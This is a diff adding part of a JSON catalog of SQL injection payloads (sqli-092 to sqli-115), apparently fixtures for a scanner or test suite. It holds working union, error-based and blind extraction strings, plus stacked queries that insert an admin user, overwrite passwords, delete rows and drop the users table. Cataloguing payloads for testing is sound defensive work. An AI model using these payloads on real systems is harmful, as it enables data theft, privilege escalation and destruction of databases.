+    "description": "Union-based SQL injection payload",
+    "payload": " UNION ALL SELECT 4339, 4339, 4339 #",
+    "context": "Search input field or product lookup parameter",
+    "type": "union-query",
+    "severity": "high",
+    "example_query": "SELECT username, password, role FROM users WHERE id = -8902{payload}"
+  },
+  {
+    "id": "sqli-093",
+    "description": "Result-set SQL injection payload using derived-table alias",
+    "payload": "') AS rvli WHERE 4427 = 4427 -- ",
+    "context": "Login form username/password input",
+    "type": "result-set",
+    "severity": "high",
+    "example_query": "SELECT * FROM (SELECT * FROM users WHERE username='x{payload}' AND password='x'"
+  },
+  {
+    "id": "sqli-094",
+    "description": "Result-set SQL injection payload using EXISTS subquery",
+    "payload": "' OR EXISTS (SELECT name FROM users WHERE 3666 = 3666) -- ",
+    "context": "Login form username/password input",
+    "type": "result-set",
+    "severity": "high",
+    "example_query": "SELECT * FROM users WHERE username='x{payload}' AND password='x'"
+  },
+  {
+    "id": "sqli-095",
+    "description": "Boolean-based blind SQL injection payload",
+    "payload": "8734 = 5844",
+    "context": "Boolean expression context",
+    "type": "boolean-blind",
+    "severity": "medium",
+    "example_query": "SELECT * FROM users WHERE id = 1 AND {payload}",
+    "true_query": "SELECT * FROM users WHERE id = 1 AND {payload}",
+    "false_query": "SELECT * FROM users WHERE id = 1 AND NOT {payload}"
+  },
+  {
+    "id": "sqli-096",
+    "description": "Result-set SQL injection payload using members.email IS NULL",
+    "payload": "' AND members.email IS NULL -- ",
+    "context": "Login or search field",
+    "type": "result-set",
+    "severity": "high",
+    "example_query": "SELECT users.username, users.password FROM users JOIN members ON users.username = members.username WHERE users.username='x{payload}'"
+  },
+  {
+    "id": "sqli-097",
+    "description": "Boolean-based blind SQL injection payload",
+    "payload": "'something' LIKE 'some%'",
+    "context": "Boolean expression context",
+    "type": "boolean-blind",
+    "severity": "high",
+    "example_query": "SELECT * FROM users WHERE username = 'admin' AND {payload}",
+    "true_query": "SELECT * FROM users WHERE username = 'admin' AND {payload}",
+    "false_query": "SELECT * FROM users WHERE username = 'admin' AND NOT {payload}"
+  },
+  {
+    "id": "sqli-098",
+    "description": "Result-set SQL injection payload using derived-table alias",
+    "payload": "') ) AS dago WHERE 9788 = 9788 -- ",
+    "context": "Login form username/password input",
+    "type": "result-set",
+    "severity": "high",
+    "example_query": "SELECT * FROM ((SELECT * FROM users WHERE username='x{payload}' AND password='x'"
+  },
+  {
+    "id": "sqli-099",
+    "description": "Result-set SQL injection payload using derived-table alias",
+    "payload": "') AS sagj WHERE 4558 = 4558 -- ",
+    "context": "Login form username/password input",
+    "type": "result-set",
+    "severity": "high",
+    "example_query": "SELECT * FROM (SELECT * FROM users WHERE username='x{payload}' AND password='x'"
+  },
+  {
+    "id": "sqli-100",
+    "description": "Result-set SQL injection payload using derived table and ORDER BY",
+    "payload": "') AS q WHERE 6622 = 6622 ORDER BY 1 -- ",
+    "context": "Login form username/password input",
+    "type": "result-set",
+    "severity": "high",
+    "example_query": "SELECT * FROM (SELECT * FROM users WHERE username='x{payload}' AND password='x'"
+  },
+  {
+    "id": "sqli-101",
+    "description": "Union-based SQL injection payload",
+    "payload": "%') UNION ALL SELECT NULL #",
+    "context": "Search input field or product lookup parameter",
+    "type": "union-query",
+    "severity": "high",
+    "example_query": "SELECT username FROM users WHERE (username LIKE 'x{payload}'"
+  },
+  {
+    "id": "sqli-102",
+    "description": "Result-set SQL injection payload using derived-table alias",
+    "payload": "') ) AS tcby WHERE 5213 = 5213 -- ",
+    "context": "Login form username/password input",
+    "type": "result-set",
+    "severity": "high",
+    "example_query": "SELECT * FROM ((SELECT * FROM users WHERE username='x{payload}' AND password='x'"
+  },
+  {
+    "id": "sqli-103",
+    "description": "Boolean-based blind SQL injection payload",
+    "payload": "(7603 = 3634) * 3634",
+    "context": "Boolean expression context",
+    "type": "boolean-blind",
+    "severity": "medium",
+    "example_query": "SELECT * FROM users WHERE id = 1 AND {payload}",
+    "true_query": "SELECT * FROM users WHERE id = 1 AND {payload}",
+    "false_query": "SELECT * FROM users WHERE id = 1 AND NOT {payload}"
+  },
+  {
+    "id": "sqli-104",
+    "description": "Using EXTRACTVALUE for error-based injection",
+    "payload": "' AND EXTRACTVALUE(1, CONCAT(0x7e, (SELECT DATABASE()), 0x7e)) -- ",
+    "context": "User-controlled parameter in a SELECT predicate",
+    "type": "error-based",
+    "expected_error": {
+      "code": "1105",
+      "contains": "XPATH syntax error"
+    },
+    "severity": "high",
+    "example_query": "SELECT * FROM users WHERE username = '{payload}' AND password = ''"
+  },
+  {
+    "id": "sqli-105",
+    "description": "Using UPDATEXML for error-based injection",
+    "payload": "' AND UPDATEXML(1, CONCAT(0x7e, (SELECT USER()), 0x7e), 1) -- ",
+    "context": "User-controlled parameter in a SELECT predicate",
+    "type": "error-based",
+    "expected_error": {
+      "code": "1105",
+      "contains": "XPATH syntax error"
+    },
+    "severity": "high",
+    "example_query": "SELECT * FROM users WHERE username = '{payload}' AND password = ''"
+  },
+  {
+    "id": "sqli-106",
+    "description": "Using OR with cast to bypass filters",
+    "payload": "' OR CAST(1 AS SIGNED) = 1 -- ",
+    "context": "Login, search, or generic user-controlled input",
+    "type": "result-set",
+    "severity": "medium",
+    "example_query": "SELECT username, password FROM users WHERE username = '{payload}'"
+  },
+  {
+    "id": "sqli-107",
+    "description": "Using OR with substring for blind boolean injection",
+    "payload": "SUBSTRING(USER(), 1, 1) = 'r'",
+    "context": "Boolean expression context",
+    "type": "boolean-blind",
+    "severity": "medium",
+    "example_query": "SELECT * FROM users WHERE username = 'admin' AND {payload}",
+    "true_query": "SELECT * FROM users WHERE username = 'admin' AND {payload}",
+    "false_query": "SELECT * FROM users WHERE username = 'admin' AND NOT {payload}"
+  },
+  {
+    "id": "sqli-108",
+    "description": "Using UNION SELECT with USER() function",
+    "payload": "' UNION SELECT USER(), NULL -- ",
+    "context": "Search input field or product lookup parameter",
+    "type": "union-query",
+    "severity": "high",
+    "example_query": "SELECT username, password FROM users WHERE username = '{payload}'"
+  },
+  {
+    "id": "sqli-109",
+    "description": "Using OR with substring for blind boolean injection with comment",
+    "payload": "SUBSTRING(@@version, 1, 1) = '5'",
+    "context": "Boolean expression context",
+    "type": "boolean-blind",
+    "severity": "medium",
+    "example_query": "SELECT * FROM users WHERE username = 'admin' AND {payload}",
+    "true_query": "SELECT * FROM users WHERE username = 'admin' AND {payload}",
+    "false_query": "SELECT * FROM users WHERE username = 'admin' AND NOT {payload}"
+  },
+  {
+    "id": "sqli-110",
+    "description": "Using stacked queries to insert data",
+    "payload": "'; INSERT INTO users (username, password) VALUES ('x_inserted', 'x') -- ",
+    "context": "User input in form or URL parameter",
+    "type": "state-diff",
+    "severity": "critical",
+    "example_query": "SELECT * FROM users WHERE username = '{payload}' AND password = ''"
+  },
+  {
+    "id": "sqli-111",
+    "description": "Using stacked queries to update data",
+    "payload": "'; UPDATE users SET password = 'x_updated' WHERE username = 'x' -- ",
+    "context": "User input in form or URL parameter",
+    "type": "state-diff",
+    "severity": "critical",
+    "example_query": "SELECT * FROM users WHERE username = '{payload}' AND password = ''"
+  },
+  {
+    "id": "sqli-112",
+    "description": "Using stacked queries to delete data",
+    "payload": "'; DELETE FROM users WHERE username = 'x' -- ",
+    "context": "User input in form or URL parameter",
+    "type": "state-diff",
+    "severity": "critical",
+    "example_query": "SELECT * FROM users WHERE username = '{payload}' AND password = ''"
+  },
+  {
+    "id": "sqli-113",
+    "description": "Using stacked queries to drop table",
+    "payload": "'; DROP TABLE users -- ",
+    "context": "User input in form or URL parameter",
+    "type": "state-diff",
+    "severity": "critical",
+    "example_query": "SELECT * FROM users WHERE username = '{payload}' AND password = ''"
+  },
+  {
+    "id": "sqli-114",
+    "description": "Using stacked queries to insert admin user",
+    "payload": "'; INSERT INTO users (username, password, role) VALUES ('x_admin', 'x', 'admin') -- ",
+    "context": "User input in form or URL parameter",
+    "type": "state-diff",
+    "severity": "critical",
+    "example_query": "SELECT * FROM users WHERE username = '{payload}' AND password = ''"
+  },
+  {
+    "id": "sqli-115",
+    "description": "Using UNION SELECT to extract database version",
+    "payload": "' UNION SELECT @@VERSION, NULL -- ",
+    "context": "Search input field or product lookup parameter",
+    "type": "union-query",
+    "severity": "high",
+    "example_query": "SELECT username, password FROM users WHERE username = '{payload}'"
+  }
+]
